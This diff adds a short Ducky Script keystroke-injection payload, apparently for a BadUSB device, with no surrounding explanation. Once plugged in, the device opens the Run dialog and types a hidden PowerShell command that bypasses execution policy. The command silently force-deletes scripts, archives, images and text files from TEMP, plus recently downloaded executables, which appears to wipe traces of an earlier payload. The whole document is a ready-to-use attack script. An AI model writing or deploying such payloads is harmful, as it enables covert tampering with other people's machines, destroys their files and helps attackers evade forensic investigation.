@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:TEMP -Include
+STRING  *.zip,*.ps1,*.png,*.txt -File -EA 0|Remove-Item -Force -EA 0;Get-ChildItem
+STRING  $env:USERPROFILE\Downloads -Filter *.exe -EA 0|Where LastWriteTime -gt
+STRING  (Get-Date).AddMinutes(-10)|Remove-Item -Force -EA 0"
+ENTER
